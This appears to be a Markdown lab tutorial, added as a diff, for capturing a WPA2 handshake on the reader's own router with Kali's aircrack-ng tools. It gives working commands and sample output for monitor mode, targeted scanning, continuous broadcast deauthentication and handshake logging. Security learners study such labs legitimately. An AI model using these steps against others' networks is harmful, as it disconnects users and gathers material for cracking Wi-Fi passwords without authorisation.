@@ -1,0 +1,179 @@
+# WPA2 Handshake Capture Lab Guide
+
+---
+
+## 1. Prepare the Virtual Machine
+
+This lab was conducted using **VMware**. If you are using another hypervisor, select the equivalent options.
+
+### Configure Network Adapter
+
+1. Open the settings for your **Kali Linux VM**.
+2. Select **Network Adapter**.
+3. Ensure the connection is set to:
+   - `NAT` (Recommended)
+   - `Host-Only`
+
+> NAT is recommended, as this lab was originally conducted using that configuration.
+
+### Configure USB Controller
+
+1. Select **USB Controller**.
+2. Set USB compatibility to:
+   - `USB 2.0`
+   - `USB 3.1`
+
+If your adapter is not detected, switch USB versions and retry.
+
+---
+
+## 2. Boot Kali Linux
+
+1. Start the Kali VM.
+2. Wait for it to fully load.
+3. Plug in your external Wi-Fi adapter.
+
+When prompted:
+
+- Select **Connect to a virtual machine**
+- Choose your Kali VM
+- Click **OK**
+
+If no pop-up appears:
+
+- Check the bottom-right of the VMware window.
+- Click the USB icon.
+- Select **Connect (Disconnect from Host)**.
+
+### Confirm Adapter Detection
+
+Open a terminal and run:
+
+```bash
+iwconfig
+
+Look for wlan0.
+
+If named differently, locate the interface with IEEE 802.11 in its description.
+
+3. Enable Monitor Mode
+sudo airmon-ng start [YOUR_INTERFACE]
+
+Verify:
+
+iwconfig
+
+Confirm the interface shows:
+
+Mode:Monitor
+
+Your interface may now appear as wlan0mon.
+
+Example:
+
+wlan0mon  IEEE 802.11  Mode:Monitor  Tx-Power=9 dBm
+          Retry short limit:7   RTS thr:off   Fragment thr:off
+          Power Management:on
+4. Network Discovery with Airodump-ng
+
+Determine your router’s MAC address.
+
+Run:
+
+sudo airodump-ng [YOUR_INTERFACE]
+Identify Your Network
+
+Look at the ESSID column.
+
+Locate your network name.
+
+Press Ctrl + C to stop scanning.
+
+Compare:
+
+The BSSID (left column)
+
+Your router’s actual MAC address
+
+Example:
+
+Real Router MAC:  F8:32:2E:2C:D4:3A
+Airodump Listing: FA:32:2E:2C:D4:3A
+
+Note the BSSID from the listing.
+
+Begin Focused Monitoring
+sudo airodump-ng --bssid [MAC_FROM_LISTING] [YOUR_INTERFACE]
+
+Example:
+
+sudo airodump-ng --bssid FA:32:2E:2C:D4:3A wlan0mon
+
+You are now monitoring your network.
+
+5. Deauthentication & Handshake Capture
+Step 1 – Open Second Terminal
+
+In Terminal 2:
+
+sudo aireplay-ng --deauth 1 -a [MAC_FROM_LISTING] [YOUR_INTERFACE]
+
+Example output:
+
+Waiting for beacon frame (BSSID: FA:32:2E:2C:D4:3A) on channel 10
+
+Take note of the channel number.
+
+Step 2 – Lock Channel & Enable Logging
+
+Return to Terminal 1 and stop monitoring (Ctrl + C).
+
+Restart monitoring with logging:
+
+sudo airodump-ng --bssid [MAC_FROM_LISTING] -c [CHANNEL] -w [OUTPUT_PATH] [YOUR_INTERFACE]
+
+Example:
+
+sudo airodump-ng --bssid FA:32:2E:2C:D4:3A -c 10 -w /home/kali/Desktop/capture wlan0mon
+
+This will:
+
+Lock to a single channel
+
+Create capture files
+
+Log handshake data
+
+Example header:
+
+CH 10 ][ Elapsed: 2 mins ][ 2026-02-26 18:45
+Step 3 – Continuous Deauthentication
+
+In Terminal 2:
+
+sudo aireplay-ng --deauth 0 -a [MAC_FROM_LISTING] [YOUR_INTERFACE]
+
+If you receive:
+
+wlan0mon is on channel 10, but the AP uses channel 6
+
+The channel has changed.
+
+Stop monitoring
+
+Restart with the updated channel
+
+Successful output example:
+
+Sending DeAuth (code 7) to broadcast -- BSSID: FA:32:2E:2C:D4:3A
+Step 4 – Confirm Handshake Capture
+
+In Terminal 1, watch for:
+
+WPA handshake: [MAC_FROM_LISTING]
+
+Once displayed:
+
+Press Ctrl + C in both terminals.
+
+Monitoring is complete.
